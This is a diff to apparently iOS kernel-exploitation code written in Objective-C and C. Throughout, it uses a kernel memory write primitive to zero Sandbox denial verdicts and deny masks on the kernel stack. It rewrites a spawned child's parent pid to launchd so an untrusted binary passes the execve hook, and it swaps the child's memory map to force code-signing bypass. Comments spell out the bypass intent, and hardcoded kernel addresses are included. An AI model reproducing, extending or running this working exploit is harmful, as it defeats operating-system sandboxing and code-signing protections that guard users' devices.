@@ -1769,7 +1769,7 @@ static void *EPSelfStackHelper(void *arg) {
     return NULL;
 }
 
-#include <time.h>
+﻿#include <time.h>
 
 typedef struct {
     uint64_t targetThread;
@@ -1779,32 +1779,45 @@ typedef struct {
     uint64_t sbMap;
     uint64_t kernLo;
     uint64_t kernHi;
-    uint64_t patchLo;
-    uint64_t patchHi;
-    uint64_t sbLo;
-    uint64_t sbHi;
-    uint64_t kstackBase;
-    uint64_t baseKsp;
+    uint64_t postLo;
+    uint64_t postHi;
+    uint64_t allprocAddr;
+    uint64_t selfProc;
+    uint32_t selfPid;
+    uint64_t kstackPtr;
     volatile int ready;
     volatile int go;
     volatile int finished;
     volatile int verdictHit;
+    volatile int hitDistinct;
+    volatile int hitWroteRes;
+    volatile int hitWroteDeny;
+    volatile int ppidPatched;
     volatile int mapPatched;
-    volatile int lrFound;
-    volatile uint64_t lrSlot;
-    volatile uint64_t mapSlot;
-    volatile uint64_t lrLast;
+    volatile int mapWrites;
+    volatile int scanCount;
+    volatile int scanReadFails;
+    volatile int kernLrCount;
+    volatile uint64_t kernLrs[16];
+    volatile uint64_t hitSlots[8];
     volatile uint64_t hitSlot;
     volatile uint64_t hitLr;
     volatile uint64_t hitRes;
     volatile uint64_t hitResAfter;
     volatile uint64_t hitArgs;
-    volatile uint64_t hitDenyBefore;
-    volatile uint64_t hitDenyAfter;
-    volatile int hitWroteRes;
-    volatile int hitWroteDeny;
-    volatile int hitDistinct;
-    volatile uint64_t hitSlots[8];
+    volatile uint32_t hitDenyBefore;
+    volatile uint32_t hitDenyAfter;
+    volatile uint64_t childProc;
+    volatile uint32_t childPid;
+    volatile uint32_t childPpidBefore;
+    volatile uint64_t firstHeadProc;
+    volatile uint32_t firstHeadProcPid;
+    volatile uint32_t firstHeadProcPpid;
+    volatile uint64_t mapSlot;
+    volatile uint64_t mapLrSlot;
+    volatile uint64_t mapLr;
+    volatile uint64_t mapBefore;
+    volatile uint64_t mapAfter;
 } EPSpawnPatchCtx;
 
 static uint64_t EPSpawnNowMs(void) {
@@ -1824,16 +1837,37 @@ static BOOL EPSpawnClearLock(TCKernel *kernel, EPSpawnPatchCtx *ctx) {
     return w;
 }
 
-static BOOL EPSpawnIsSandboxCand(uint64_t v, uint64_t slide);
+/* Only sb_evaluate()'s reporting call site has the verdict-qword geometry:
+ * report saves x30 at sp_report+0x118 (slot), so sp_eval = slot+8,
+ * result qword [sp_eval+0x18] = slot+0x20, and eval's saved x19 (the
+ * sandbox args/profile pointer whose +0xa0 is the deny mask) = slot+0x60. */
+static BOOL EPSpawnIsSandboxVerdictLr(uint64_t v, uint64_t slide) {
+    return v == (0xfffffe000a86fdf4ULL + slide);
+}
+
+static void EPSpawnNoteKernLr(EPSpawnPatchCtx *ctx, uint64_t v) {
+    int n = ctx->kernLrCount;
+    if (n >= 16) return;
+    for (int i = 0; i < n; ++i)
+        if (ctx->kernLrs[i] == v) return;
+    ctx->kernLrs[n] = v;
+    ctx->kernLrCount = n + 1;
+}
 
 static int EPSpawnScanStack(TCKernel *kernel, EPSpawnPatchCtx *ctx,
                             uint8_t *buf) {
     uint64_t ksRaw = 0;
-    if (!EPRead(kernel, ctx->targetThread + 0x150, &ksRaw, 8)) return 0;
+    if (!EPRead(kernel, ctx->targetThread + 0x150, &ksRaw, 8)) {
+        ctx->scanReadFails++;
+        return 0;
+    }
     uint64_t kstack = EPNormalizePointer(ksRaw);
-    if (!EPIsKernelPointer(kstack)) return 0;
+    if (!EPIsKernelPointer(kstack)) {
+        ctx->scanReadFails++;
+        return 0;
+    }
+    ctx->kstackPtr = kstack;
     uint64_t base = kstack & ~0x3fffULL;
-    ctx->kstackBase = base;
     uint64_t kspRaw = 0, ksp = 0;
     if (EPRead(kernel, kstack + 0x60, &kspRaw, 8))
         ksp = EPNormalizePointer(kspRaw);
@@ -1841,30 +1875,33 @@ static int EPSpawnScanStack(TCKernel *kernel, EPSpawnPatchCtx *ctx,
     if (EPIsKernelPointer(ksp) && ksp >= base && ksp < base + 0x4000)
         start = ksp & ~7ULL;
     size_t len = (size_t)(base + 0x4000 - start);
-    if (len > 0x4000) { start = base; len = 0x4000; }
+    if (len > 0x4000 || len < 0x40) { start = base; len = 0x4000; }
     for (size_t off = 0; off < len; off += 0x1000) {
         size_t chunk = len - off > 0x1000 ? 0x1000 : len - off;
-        if (!EPRead(kernel, start + off, buf + off, chunk)) return 0;
+        if (!EPRead(kernel, start + off, buf + off, chunk)) {
+            ctx->scanReadFails++;
+            return 0;
+        }
     }
+    ctx->scanCount++;
     int actions = 0;
     const uint64_t *words = (const uint64_t *)buf;
     size_t nwords = len / 8;
-    uint64_t bestKernSlot = 0, bestKernLr = 0;
+    int sandboxPatched = 0;
+    uint64_t bestPostSlot = 0, bestPostLr = 0;
     for (size_t i = 0; i < nwords; ++i) {
         uint64_t vRaw = words[i];
         uint64_t v = EPNormalizePointer(vRaw);
         if (!EPIsKernelPointer(v)) continue;
         uint64_t slot = start + (uint64_t)i * 8;
-        /* 1) Sandbox denial parked on the reporting lock: result qword at
-         * slot+0x20 begins with 0x60000005 and caller LR is in Sandbox kext. */
-        if (EPSpawnIsSandboxCand(v, ctx->slide) &&
-            slot + 0x28 <= base + 0x4000) {
+        if (!sandboxPatched && EPSpawnIsSandboxVerdictLr(v, ctx->slide) &&
+            slot + 0x68 <= base + 0x4000) {
             uint64_t res = 0;
             if (EPRead(kernel, slot + 0x20, &res, 8) &&
                 ((res >> 32) == 0x60000005ULL)) {
-                uint64_t sx = 0;
-                (void)EPRead(kernel, slot - 0x10, &sx, 8);
-                uint64_t args = EPNormalizePointer(sx);
+                uint64_t sxRaw = 0, args = 0;
+                (void)EPRead(kernel, slot + 0x60, &sxRaw, 8);
+                args = EPNormalizePointer(sxRaw);
                 uint64_t zero = 0;
                 BOOL wroteRes = [kernel writeBuffer:slot + 0x20
                                                input:&zero size:8];
@@ -1872,13 +1909,14 @@ static int EPSpawnScanStack(TCKernel *kernel, EPSpawnPatchCtx *ctx,
                 (void)EPRead(kernel, slot + 0x20, &resAfter, 8);
                 BOOL wroteDeny = NO;
                 uint32_t denyBefore = 0, denyAfter = 0;
-                BOOL argsOK = EPIsKernelPointer(args);
-                if (argsOK) {
+                if (EPIsKernelPointer(args)) {
                     (void)EPRead(kernel, args + 0xa0, &denyBefore, 4);
-                    uint32_t z32 = 0;
-                    wroteDeny = [kernel writeBuffer:args + 0xa0
-                                              input:&z32 size:4];
-                    (void)EPRead(kernel, args + 0xa0, &denyAfter, 4);
+                    if (denyBefore != 0) {
+                        uint32_t z32 = 0;
+                        wroteDeny = [kernel writeBuffer:args + 0xa0
+                                                  input:&z32 size:4];
+                        (void)EPRead(kernel, args + 0xa0, &denyAfter, 4);
+                    }
                 }
                 ctx->verdictHit++;
                 BOOL known = NO;
@@ -1897,42 +1935,47 @@ static int EPSpawnScanStack(TCKernel *kernel, EPSpawnPatchCtx *ctx,
                 ctx->hitWroteRes = wroteRes ? 1 : 0;
                 ctx->hitWroteDeny = wroteDeny ? 1 : 0;
                 EPSpawnClearLock(kernel, ctx);
+                sandboxPatched = 1;
                 actions++;
-                /* Patch only the innermost parked Sandbox frame per scan
-                 * (EPSBLOCK geometry); outer frames may still be computing. */
-                break;
             }
         }
-        /* 2) Track the highest active return address into kern_exec; its slot
-         * is kern_exec_sp-8, and kern_exec's saved x25 slot for the current
-         * callee is slot-0x40. */
-        if (ctx->verdictHit && v >= ctx->kernLo && v < ctx->kernHi) {
-            if (slot > bestKernSlot) {
-                bestKernSlot = slot;
-                bestKernLr = v;
+        if (v >= ctx->kernLo && v < ctx->kernHi)
+            EPSpawnNoteKernLr(ctx, v);
+        if (ctx->postLo && ctx->postHi &&
+            v >= ctx->postLo && v < ctx->postHi) {
+            if (slot > bestPostSlot) {
+                bestPostSlot = slot;
+                bestPostLr = v;
             }
         }
     }
-    if (bestKernSlot && !ctx->lrFound) {
-        ctx->lrFound = 1;
-        ctx->lrSlot = bestKernSlot;
-        ctx->mapSlot = bestKernSlot - 0x40;
-        ctx->lrLast = bestKernLr;
+    if (bestPostSlot) {
+        /* The highest kern_exec return-address slot is the saved x30 of
+         * kern_exec's immediate callee, i.e. kern_exec_sp - 8. The new map
+         * local lives at [kern_exec_sp + 0x40], so mapSlot = slot + 0x48. */
+        uint64_t mapSlot = bestPostSlot + 0x48;
+        uint64_t before = 0;
+        if (EPRead(kernel, mapSlot, &before, 8)) {
+            uint64_t beforeNorm = EPNormalizePointer(before);
+            if (EPIsKernelPointer(beforeNorm) && beforeNorm != ctx->sbMap) {
+                BOOL w = [kernel writeBuffer:mapSlot
+                                       input:&ctx->sbMap size:8];
+                uint64_t after = 0;
+                (void)EPRead(kernel, mapSlot, &after, 8);
+                if (w && after == ctx->sbMap) {
+                    ctx->mapPatched++;
+                    ctx->mapWrites++;
+                    ctx->mapSlot = mapSlot;
+                    ctx->mapLrSlot = bestPostSlot;
+                    ctx->mapLr = bestPostLr;
+                    ctx->mapBefore = before;
+                    ctx->mapAfter = after;
+                    actions++;
+                }
+            }
+        }
     }
     return actions;
-}
-
-static BOOL EPSpawnIsSandboxCand(uint64_t v, uint64_t slide) {
-    const uint64_t cands[4] = {
-        0xfffffe000a856c48ULL,
-        0xfffffe000a857e90ULL,
-        0xfffffe000a86689cULL,
-        0xfffffe000a86fdf4ULL
-    };
-    for (int i = 0; i < 4; ++i) {
-        if (v == cands[i] + slide) return YES;
-    }
-    return NO;
 }
 
 static int EPSpawnScrubStale(TCKernel *kernel, EPSpawnPatchCtx *ctx) {
@@ -1951,9 +1994,9 @@ static int EPSpawnScrubStale(TCKernel *kernel, EPSpawnPatchCtx *ctx) {
     }
     int scrubbed = 0;
     const uint64_t *words = (const uint64_t *)buf;
-    for (size_t i = 0; i + 5 < 0x4000 / 8; ++i) {
+    for (size_t i = 0; i + 0x68 / 8 < 0x4000 / 8; ++i) {
         uint64_t v = EPNormalizePointer(words[i]);
-        if (!EPSpawnIsSandboxCand(v, ctx->slide)) continue;
+        if (!EPSpawnIsSandboxVerdictLr(v, ctx->slide)) continue;
         uint64_t slot = base + (uint64_t)i * 8;
         uint64_t res = 0;
         if (!EPRead(kernel, slot + 0x20, &res, 8)) continue;
@@ -1966,98 +2009,82 @@ static int EPSpawnScrubStale(TCKernel *kernel, EPSpawnPatchCtx *ctx) {
     return scrubbed;
 }
 
-static uint64_t EPSpawnReadKSP(TCKernel *kernel, EPSpawnPatchCtx *ctx) {
-    uint64_t ksRaw = 0;
-    if (!EPRead(kernel, ctx->targetThread + 0x150, &ksRaw, 8)) return 0;
-    uint64_t kstack = EPNormalizePointer(ksRaw);
-    if (!EPIsKernelPointer(kstack)) return 0;
-    uint64_t kspRaw = 0;
-    if (!EPRead(kernel, kstack + 0x60, &kspRaw, 8)) return 0;
-    uint64_t ksp = EPNormalizePointer(kspRaw);
-    return EPIsKernelPointer(ksp) ? ksp : 0;
-}
-
 static void *EPSpawnPatchHelper(void *arg) {
     EPSpawnPatchCtx *ctx = (EPSpawnPatchCtx *)arg;
     TCKernel *kernel = TCKernel.shared;
     uint8_t *buf = malloc(0x4000);
-    ctx->baseKsp = EPSpawnReadKSP(kernel, ctx);
     ctx->ready = 1;
     while (!ctx->go && !ctx->finished) usleep(100);
     uint64_t t0 = EPSpawnNowMs();
-    unsigned iters = 0;
-    uint64_t lastKsp = 0;
-    int stableCount = 0;
+    uint64_t prevHead = 0;
     uint64_t lastVerdictMs = 0;
     int seenVerdict = 0;
     BOOL needRearm = NO;
     while (!ctx->finished && buf) {
         uint64_t elapsed = EPSpawnNowMs() - t0;
         if (elapsed > 6000) break;
-        ++iters;
+        /* Find the posix_spawn child as soon as fork1 links it into allproc
+         * (LIST_INSERT_HEAD) and set its p_ppid to 1 so Sandbox's execve
+         * hook sees launchd as the parent and permits an untrusted binary. */
+        if (!ctx->ppidPatched && ctx->allprocAddr) {
+            uint64_t headRaw = 0;
+            if (EPRead(kernel, ctx->allprocAddr, &headRaw, 8)) {
+                uint64_t p = EPNormalizePointer(headRaw);
+                if (p && p != prevHead) {
+                    uint64_t probe = p;
+                    for (int hop = 0; hop < 6 && EPIsKernelPointer(probe);
+                         ++hop) {
+                        uint32_t pid = 0, ppid = 0;
+                        BOOL r1 = EPRead(kernel, probe + 0x60, &pid, 4);
+                        BOOL r2 = EPRead(kernel, probe + 0x20, &ppid, 4);
+                        if (r1 && r2) {
+                            if (ctx->firstHeadProc == 0) {
+                                ctx->firstHeadProc = probe;
+                                ctx->firstHeadProcPid = pid;
+                                ctx->firstHeadProcPpid = ppid;
+                            }
+                            if (pid > 1 && pid != ctx->selfPid &&
+                                ppid == ctx->selfPid) {
+                                uint32_t one = 1;
+                                BOOL w = [kernel writeBuffer:probe + 0x20
+                                                       input:&one size:4];
+                                uint32_t back = 0;
+                                (void)EPRead(kernel, probe + 0x20, &back, 4);
+                                if (w && back == 1) {
+                                    ctx->ppidPatched = 1;
+                                    ctx->childProc = probe;
+                                    ctx->childPid = pid;
+                                    ctx->childPpidBefore = ppid;
+                                }
+                                break;
+                            }
+                        }
+                        uint64_t nextRaw = 0;
+                        if (!EPRead(kernel, probe, &nextRaw, 8)) break;
+                        uint64_t next = EPNormalizePointer(nextRaw);
+                        if (!next || next == probe) break;
+                        probe = next;
+                    }
+                    prevHead = p;
+                }
+            }
+        }
         if (needRearm && EPSpawnNowMs() - lastVerdictMs >= 1) {
-            uint64_t dummy = 0;
             uint32_t lw = [kernel read32OrZero:ctx->lockAddr + 8];
             uint32_t nw = lw | 0x00410000u;
             uint64_t z = 0;
             (void)[kernel writeBuffer:ctx->msgAddr input:&z size:8];
             (void)[kernel writeBuffer:ctx->lockAddr + 8 input:&nw size:4];
-            (void)dummy;
             needRearm = NO;
         }
+        int acts = EPSpawnScanStack(kernel, ctx, buf);
+        (void)acts;
         if (ctx->verdictHit != seenVerdict) {
             seenVerdict = ctx->verdictHit;
             lastVerdictMs = EPSpawnNowMs();
             needRearm = YES;
-            ctx->lrFound = 0;
-            ctx->lrSlot = 0;
-            ctx->mapSlot = 0;
         }
-        uint64_t ksp = EPSpawnReadKSP(kernel, ctx);
-        if (!ctx->verdictHit) {
-            if (ksp && ksp != ctx->baseKsp) {
-                if (ksp == lastKsp) {
-                    stableCount++;
-                } else {
-                    lastKsp = ksp;
-                    stableCount = 1;
-                }
-                if (stableCount >= 3) {
-                    int acts = EPSpawnScanStack(kernel, ctx, buf);
-                    if (acts > 0) {
-                        ctx->lrFound = 0;
-                        ctx->lrSlot = 0;
-                        ctx->mapSlot = 0;
-                    }
-                }
-            } else {
-                stableCount = 0;
-            }
-            if (!ctx->verdictHit && elapsed > 1500) {
-                EPSpawnClearLock(kernel, ctx);
-            }
-            usleep(150);
-            continue;
-        }
-        if (!ctx->lrFound || (iters & 0x1f) == 0) {
-            (void)EPSpawnScanStack(kernel, ctx, buf);
-        }
-        if (!ctx->lrFound) {
-            usleep(80);
-            continue;
-        }
-        uint64_t vRaw = 0;
-        if (EPRead(kernel, ctx->lrSlot, &vRaw, 8)) {
-            uint64_t v = EPNormalizePointer(vRaw);
-            ctx->lrLast = v;
-            if (ctx->patchLo && ctx->patchHi &&
-                v >= ctx->patchLo && v < ctx->patchHi) {
-                if ([kernel writeBuffer:ctx->mapSlot
-                                  input:&ctx->sbMap size:8]) {
-                    ctx->mapPatched++;
-                }
-            }
-        }
+        usleep(10);
     }
     EPSpawnClearLock(kernel, ctx);
     if (buf) free(buf);
@@ -2144,10 +2171,11 @@ BOOL TCExecSpawnChildAttachProbe(NSString **summary, NSError **error) {
     char exe[PATH_MAX] = {0};
     uint32_t exeSize = sizeof(exe);
     (void)_NSGetExecutablePath(exe, &exeSize);
+    uint32_t selfPpid = [kernel read32OrZero:selfProc + 0x20];
     TCTweakCoreWatcherLog([NSString stringWithFormat:
-        @"EPSPAWN begin selfTask=0x%llx sbMap=0x%llx myThr=0x%llx exe=%s",
+        @"EPSPAWN begin selfTask=0x%llx sbMap=0x%llx myThr=0x%llx selfPpid=%u exe=%s",
         (unsigned long long)selfTask, (unsigned long long)sbMap,
-        (unsigned long long)myThr, exe]);
+        (unsigned long long)myThr, (unsigned)selfPpid, exe]);
 
     EPSpawnPatchCtx ctx;
     memset(&ctx, 0, sizeof(ctx));
@@ -2158,75 +2186,18 @@ BOOL TCExecSpawnChildAttachProbe(NSString **summary, NSError **error) {
     ctx.sbMap = sbMap;
     ctx.kernLo = 0xfffffe000aff48a0ULL + kernel.kernelSlide;
     ctx.kernHi = 0xfffffe000aff5400ULL + kernel.kernelSlide;
-    ctx.patchLo = 0xfffffe000aff5080ULL + kernel.kernelSlide;
-    ctx.patchHi = 0xfffffe000aff5140ULL + kernel.kernelSlide;
-    ctx.sbLo = 0xfffffe000a840000ULL + kernel.kernelSlide;
-    ctx.sbHi = 0xfffffe000a900000ULL + kernel.kernelSlide;
-    uint64_t lw0 = 0, m0 = 0;
-    BOOL armed = EPSpawnArmLock(kernel, lockAddr, &lw0, &m0);
-    ctx.msgAddr = msgAddr;
+    ctx.postLo = 0xfffffe000aff4d28ULL + kernel.kernelSlide;
+    ctx.postHi = 0xfffffe000aff5028ULL + kernel.kernelSlide;
+    ctx.allprocAddr = [TCProcess.shared allprocAddress];
+    ctx.selfProc = selfProc;
+    ctx.selfPid = (uint32_t)getpid();
     int scrubbed = EPSpawnScrubStale(kernel, &ctx);
     TCTweakCoreWatcherLog([NSString stringWithFormat:
-        @"EPSPAWN scrub staleSandboxSlots=%d", scrubbed]);
-    /* Diagnostic: query sandbox_check("process-fork") with the same
-     * reporting-lock verdict patch; no fork side effects. */
-    {
-        EPSpawnPatchCtx sctx;
-        memset(&sctx, 0, sizeof(sctx));
-        sctx.targetThread = myThr;
-        sctx.lockAddr = lockAddr;
-        sctx.msgAddr = msgAddr;
-        sctx.slide = kernel.kernelSlide;
-        sctx.sbMap = sbMap;
-        sctx.sbLo = ctx.sbLo;
-        sctx.sbHi = ctx.sbHi;
-        (void)EPSpawnScrubStale(kernel, &sctx);
-        uint64_t slw = 0, sm = 0;
-        BOOL sarmed = EPSpawnArmLock(kernel, lockAddr, &slw, &sm);
-        pthread_t shelper;
-        int spr = pthread_create(&shelper, NULL, EPSpawnPatchHelper, &sctx);
-        if (spr == 0) {
-            while (!sctx.ready) usleep(500);
-            sctx.go = 1;
-            typedef int (*sandbox_check_fn)(pid_t, const char *, int, ...);
-            sandbox_check_fn sc = (sandbox_check_fn)dlsym(RTLD_DEFAULT,
-                                                          "sandbox_check");
-            errno = 0;
-            int sv = sc ? sc(getpid(), "process-fork", 0) : -99;
-            int serr = errno;
-            sctx.finished = 1;
-            pthread_join(shelper, NULL);
-            TCTweakCoreWatcherLog([NSString stringWithFormat:
-                @"EPSPAWN sbxtest armed=%d ret=%d errno=%d hit=%d "
-                @"distinct=%d slot0=0x%llx slot1=0x%llx res=0x%llx->0x%llx "
-                @"args=0x%llx deny=0x%x->0x%x wr=%d/%d",
-                sarmed, sv, serr, sctx.verdictHit, sctx.hitDistinct,
-                (unsigned long long)sctx.hitSlots[0],
-                (unsigned long long)sctx.hitSlots[1],
-                (unsigned long long)sctx.hitRes,
-                (unsigned long long)sctx.hitResAfter,
-                (unsigned long long)sctx.hitArgs,
-                (unsigned)sctx.hitDenyBefore, (unsigned)sctx.hitDenyAfter,
-                sctx.hitWroteRes, sctx.hitWroteDeny]);
-        } else {
-            EPSpawnClearLock(kernel, &sctx);
-        }
-    }
-    /* reset shared context for posix_spawn proper */
-    memset(&ctx, 0, sizeof(ctx));
-    ctx.targetThread = myThr;
-    ctx.lockAddr = lockAddr;
-    ctx.msgAddr = msgAddr;
-    ctx.slide = kernel.kernelSlide;
-    ctx.sbMap = sbMap;
-    ctx.kernLo = 0xfffffe000aff48a0ULL + kernel.kernelSlide;
-    ctx.kernHi = 0xfffffe000aff5400ULL + kernel.kernelSlide;
-    ctx.patchLo = 0xfffffe000aff5080ULL + kernel.kernelSlide;
-    ctx.patchHi = 0xfffffe000aff5140ULL + kernel.kernelSlide;
-    ctx.sbLo = 0xfffffe000a840000ULL + kernel.kernelSlide;
-    ctx.sbHi = 0xfffffe000a900000ULL + kernel.kernelSlide;
-    lw0 = 0; m0 = 0;
-    armed = EPSpawnArmLock(kernel, lockAddr, &lw0, &m0);
+        @"EPSPAWN scrub staleSandboxSlots=%d allproc=0x%llx",
+        scrubbed, (unsigned long long)ctx.allprocAddr]);
+
+    uint64_t lw0 = 0, m0 = 0;
+    BOOL armed = EPSpawnArmLock(kernel, lockAddr, &lw0, &m0);
     ctx.msgAddr = msgAddr;
     pthread_t helper;
     int pr = pthread_create(&helper, NULL, EPSpawnPatchHelper, &ctx);
@@ -2251,21 +2222,54 @@ BOOL TCExecSpawnChildAttachProbe(NSString **summary, NSError **error) {
     ctx.finished = 1;
     pthread_join(helper, NULL);
     EPLogMsgbufDelta(kernel, spawnSnap, @"EPSPAWN_SPAWN");
+
+    /* Restore the child's real parent pid now that the execve hook has run. */
+    BOOL ppidRestored = NO;
+    if (ctx.ppidPatched && ctx.childProc) {
+        uint32_t restore = ctx.selfPid;
+        (void)[kernel writeBuffer:ctx.childProc + 0x20
+                             input:&restore size:4];
+        uint32_t back = 0;
+        (void)EPRead(kernel, ctx.childProc + 0x20, &back, 4);
+        ppidRestored = (back == restore);
+    }
+
+    NSString *lrList = [NSMutableString string];
+    for (int i = 0; i < ctx.kernLrCount && i < 16; ++i) {
+        uint64_t lr = ctx.kernLrs[i];
+        [(NSMutableString *)lrList appendFormat:@"%s0x%llx",
+            i ? "," : "", (unsigned long long)(lr - ctx.slide)];
+    }
     TCTweakCoreWatcherLog([NSString stringWithFormat:
         @"EPSPAWN spawn armed=%d sr=%d errno=%d child=%d verdictHit=%d "
-        @"distinct=%d slot0=0x%llx slot1=0x%llx hitSlot=0x%llx hitLr=0x%llx hitRes=0x%llx->0x%llx wrRes=%d "
-        @"args=0x%llx deny=0x%x->0x%x wrDeny=%d "
-        @"lrFound=%d lrSlot=0x%llx lrLast=0x%llx mapSlot=0x%llx mapPatched=%d",
+        @"distinct=%d slot0=0x%llx slot1=0x%llx hitSlot=0x%llx hitLr=0x%llx "
+        @"hitRes=0x%llx->0x%llx wrRes=%d args=0x%llx deny=0x%x->0x%x wrDeny=%d",
         armed, sr, sErr, (int)child, ctx.verdictHit,
         ctx.hitDistinct, (unsigned long long)ctx.hitSlots[0],
         (unsigned long long)ctx.hitSlots[1],
-        (unsigned long long)ctx.hitSlot, (unsigned long long)ctx.hitLr,
-        (unsigned long long)ctx.hitRes, (unsigned long long)ctx.hitResAfter,
+        (unsigned long long)ctx.hitSlot,
+        (unsigned long long)(ctx.hitLr - ctx.slide),
+        (unsigned long long)ctx.hitRes,
+        (unsigned long long)ctx.hitResAfter,
         ctx.hitWroteRes, (unsigned long long)ctx.hitArgs,
         (unsigned)ctx.hitDenyBefore, (unsigned)ctx.hitDenyAfter,
-        ctx.hitWroteDeny, ctx.lrFound,
-        (unsigned long long)ctx.lrSlot, (unsigned long long)ctx.lrLast,
-        (unsigned long long)ctx.mapSlot, ctx.mapPatched]);
+        ctx.hitWroteDeny]);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPSPAWN map ppidPatched=%d childProc=0x%llx childPid=%u "
+        @"firstHead=0x%llx firstPid=%u firstPpid=%u ppidRestored=%d "
+        @"mapPatched=%d mapWrites=%d mapSlot=0x%llx mapLrSlot=0x%llx "
+        @"mapLr=0x%llx mapBefore=0x%llx mapAfter=0x%llx scans=%d readFails=%d "
+        @"kernLrs=[%@]",
+        ctx.ppidPatched, (unsigned long long)ctx.childProc, ctx.childPid,
+        (unsigned long long)ctx.firstHeadProc, ctx.firstHeadProcPid,
+        ctx.firstHeadProcPpid, ppidRestored,
+        ctx.mapPatched, ctx.mapWrites, (unsigned long long)ctx.mapSlot,
+        (unsigned long long)ctx.mapLrSlot,
+        (unsigned long long)(ctx.mapLr ? ctx.mapLr - ctx.slide : 0),
+        (unsigned long long)ctx.mapBefore,
+        (unsigned long long)ctx.mapAfter,
+        ctx.scanCount, ctx.scanReadFails, lrList]);
+
     BOOL sbAllowsOK = NO, sbAllowsBit = NO;
     uint64_t allows = 0;
     BOOL childMapIsSB = NO;
@@ -2278,19 +2282,17 @@ BOOL TCExecSpawnChildAttachProbe(NSString **summary, NSError **error) {
         uint64_t cProc = cInfo.procAddress;
         uint64_t cTask = cProc ? EPTaskForProc(kernel, cProc, NULL) : 0;
         uint64_t cMapRaw = 0, cMap = 0;
-        if (cTask && EPRead(kernel, cTask + EPTaskMapOffset, &cMapRaw, 8)) {
+        if (cTask && EPRead(kernel, cTask + EPTaskMapOffset, &cMapRaw, 8))
             cMap = EPNormalizePointer(cMapRaw);
-        }
         childMapIsSB = cMap && cMap == sbMap;
+        uint32_t cPpid = cProc ? [kernel read32OrZero:cProc + 0x20] : 0;
         TCTweakCoreWatcherLog([NSString stringWithFormat:
             @"EPSPAWN child pid=%d proc=0x%llx task=0x%llx map=0x%llx "
-            @"isSB=%d", (int)child, (unsigned long long)cProc,
+            @"isSB=%d ppid=%u mapRaw=0x%llx",
+            (int)child, (unsigned long long)cProc,
             (unsigned long long)cTask, (unsigned long long)cMap,
-            childMapIsSB]);
+            childMapIsSB, (unsigned)cPpid, (unsigned long long)cMapRaw]);
         if (childMapIsSB) {
-            /* Attach Hvrizxn as tracer of the suspended child: AMFI passes
-             * (child has get-task-allow), Sandbox verdict is patched, then
-             * cs_allow_invalid(child) runs with child->task->map == SB map. */
             EPSpawnPatchCtx actx;
             memset(&actx, 0, sizeof(actx));
             actx.targetThread = myThr;
@@ -2300,10 +2302,10 @@ BOOL TCExecSpawnChildAttachProbe(NSString **summary, NSError **error) {
             actx.sbMap = sbMap;
             actx.kernLo = ctx.kernLo;
             actx.kernHi = ctx.kernHi;
-            actx.patchLo = 0;
-            actx.patchHi = 0;
-            actx.sbLo = ctx.sbLo;
-            actx.sbHi = ctx.sbHi;
+            actx.postLo = 0;
+            actx.postHi = 0;
+            actx.selfProc = selfProc;
+            actx.selfPid = (uint32_t)getpid();
             uint64_t lw1 = 0, m1 = 0;
             BOOL armed2 = EPSpawnArmLock(kernel, lockAddr, &lw1, &m1);
             pthread_t helper2;
@@ -2320,11 +2322,10 @@ BOOL TCExecSpawnChildAttachProbe(NSString **summary, NSError **error) {
                 pthread_join(helper2, NULL);
                 TCTweakCoreWatcherLog([NSString stringWithFormat:
                     @"EPSPAWN attach armed=%d ret=%d errno=%d verdictHit=%d "
-                    @"hitSlot=0x%llx hitLr=0x%llx hitRes=0x%llx",
+                    @"hitSlot=0x%llx hitLr=0x%llx",
                     armed2, ar, ae, actx.verdictHit,
                     (unsigned long long)actx.hitSlot,
-                    (unsigned long long)actx.hitLr,
-                    (unsigned long long)actx.hitRes]);
+                    (unsigned long long)(actx.hitLr ? actx.hitLr - ctx.slide : 0)]);
             } else {
                 EPSpawnClearLock(kernel, &actx);
                 TCTweakCoreWatcherLog([NSString stringWithFormat:
@@ -2342,8 +2343,8 @@ BOOL TCExecSpawnChildAttachProbe(NSString **summary, NSError **error) {
         (void)waitpid(child, NULL, WNOHANG);
     }
     if (summary) *summary = [NSString stringWithFormat:
-        @"spawn sr=%d child=%d verdict=%d lrFound=%d patched=%d childMapSB=%d sbAllows=0x%llx",
-        sr, (int)child, ctx.verdictHit, ctx.lrFound, ctx.mapPatched,
+        @"spawn sr=%d child=%d verdict=%d ppidPatch=%d mapPatch=%d childMapSB=%d sbAllows=0x%llx",
+        sr, (int)child, ctx.verdictHit, ctx.ppidPatched, ctx.mapPatched,
         childMapIsSB, (unsigned long long)allows];
     if (!childMapIsSB || !sbAllowsBit) {
         if (error) *error = EPError(256, [NSString stringWithFormat:
